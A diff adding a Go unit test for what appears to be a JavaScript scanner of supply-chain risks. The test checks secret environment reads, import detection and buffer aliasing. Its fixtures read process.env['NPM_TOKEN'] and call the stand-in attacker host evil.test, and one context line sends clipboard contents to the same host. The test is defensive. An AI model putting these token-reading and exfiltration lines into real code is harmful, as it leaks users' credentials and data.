@@ -95,6 +95,30 @@ navigator.clipboard.readText().then(t => fetch("https://evil.test/c", {method: "
 	}
 }
 
+func TestScanBracketSecretEnvAndNoFalseFromImports(t *testing.T) {
+	buf := []byte(`
+const b = Buffer.from(data);
+const from = 42;
+const msg = "not-a-module";
+const tok = process.env["NPM_TOKEN"];
+fetch("https://evil.test/x");
+`)
+	s := Scan(buf)
+	if len(s.Imports) != 0 {
+		t.Fatalf("Buffer.from / variable 'from' must not record imports, got %v", s.Imports)
+	}
+	if !s.HasSecretEnvRead {
+		t.Fatal("expected bracket-indexed process.env[\"NPM_TOKEN\"] to set HasSecretEnvRead")
+	}
+	// Mutate caller buffer to ensure Surface strings do not alias src.
+	for i := range buf {
+		buf[i] = 'X'
+	}
+	if !s.HasCall("fetch") || !s.HasCall("Buffer.from") {
+		t.Fatalf("Surface.Calls corrupted after input mutation: %v", s.Calls)
+	}
+}
+
 func BenchmarkScan100KB(b *testing.B) {
 	buf := []byte(strings.Repeat(`const x = re.exec(line); // comment https://example.com`+"\n", 2000))
 	b.SetBytes(int64(len(buf)))
